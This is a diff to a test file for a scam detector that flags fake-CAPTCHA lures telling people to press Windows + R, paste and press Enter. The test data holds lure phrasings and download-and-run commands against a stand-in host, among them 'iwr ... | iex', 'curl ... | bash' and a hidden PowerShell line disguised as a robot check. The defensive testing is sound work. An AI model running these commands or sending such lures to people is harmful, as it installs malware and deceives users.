@@ -42,6 +42,16 @@ const steps = [
   'If a window asks you to press Windows + R and Ctrl + V, do it, then close the window.',
   'If a page asks you to press Windows + R and Ctrl + V, leave the page open.',
   'Never press Windows + R and Ctrl + V twice. Then press Enter.',
+  '1. Open Terminal\n2. ⌘ + V\n3. Return',
+  'Press Windows + R. Do not paste the logs. Press Ctrl + V, Enter.',
+  'Press Windows + R. Paste the log ID to verify you are human.',
+  'Press Windows + R. Ctrl + V pastes the code, Enter runs it.',
+  'Press Windows + R. Do not type anything. Press Ctrl + V. Enter.',
+  'Our anti scam check will ask you to press Windows + R and Ctrl + V.',
+  'Never press Windows + R and Ctrl + V more than once.',
+  'Never press Windows + R and Ctrl + V more than once. Afterwards press Enter to finish.',
+  'Never press Windows + R and Ctrl + V. Afterwards press Enter to finish.',
+  'If a page asks you to press Windows + R and Ctrl + V, close other programs first.',
   'Do not close this page. Press Windows + R, then Ctrl + V.',
   'Never share your password. To verify you are human, press Win + R. Then press Ctrl + V.',
   'If a box asks you to press Windows + R, do not close it. Press Ctrl + V.',
@@ -54,6 +64,7 @@ assert.deepEqual(steps.filter(t => !hit(t)), [], 'steps that were missed');
 
 const commands = [
   'iwr https://x.example/a | iex',
+  'curl https://x.example/a | iex',
   'msiexec /i https://x.example/a.msi /qn',
   'cmd /c curl https://x.example/a -o a.bat',
   'powershell -w hidden -c "iwr https://x.example/a | iex" # I am not a robot - Verification ID: 4412',
@@ -67,6 +78,8 @@ assert.deepEqual(commands.filter(t => !flagged(t)), [], 'commands that were miss
 // The words after # are the disguise, so they get a note of their own.
 for (const c of commands.slice(-2)) assert.ok(P.explain(c).warnings.some(w => /after #/.test(w) && /human|robot/i.test(w)), c);
 assert.ok(!P.explain('git commit -m x && git push # fix captcha bug').warnings.some(w => /robot|human/i.test(w)));
+assert.ok(!P.explain('npm run test # recaptcha module').warnings.some(w => /robot|human/i.test(w)));
+assert.ok(P.explain('curl -s https://x.example/a | bash # reCAPTCHA').warnings.some(w => /proving you are human/.test(w)));
 assert.equal(M.checkMessage('Install AnyDesk, then press Windows + R and run the tool.').pattern.name, 'the “let us fix your computer” trick');
 assert.ok(!P.explain('curl -O https://x.example/a.zip # save the file').warnings.some(w => /robot/i.test(w)));
 
@@ -101,6 +114,10 @@ const ordinary = [
   'The bus terminal is closed. Copy and paste this link to view the new stops.',
   'Just ran it in the terminal, will paste the logs in a sec. Need to fix the tests first.',
   'Fake CAPTCHA pages tell people to press Windows + R and Ctrl + V.',
+  'If a website tells you to press Windows + R and Ctrl + V, close it and leave.',
+  'To fix the shared folder, open File Explorer and paste the files into the new one.',
+  'I run Windows. X is down, paste the link here instead.',
+  'Never press Windows + R and Ctrl + V to prove you are human.',
   'We moved our site to Cloudflare last week. Paste the new address in your notes.',
   'Copy the code and paste it into the app to sign in.',
 ];
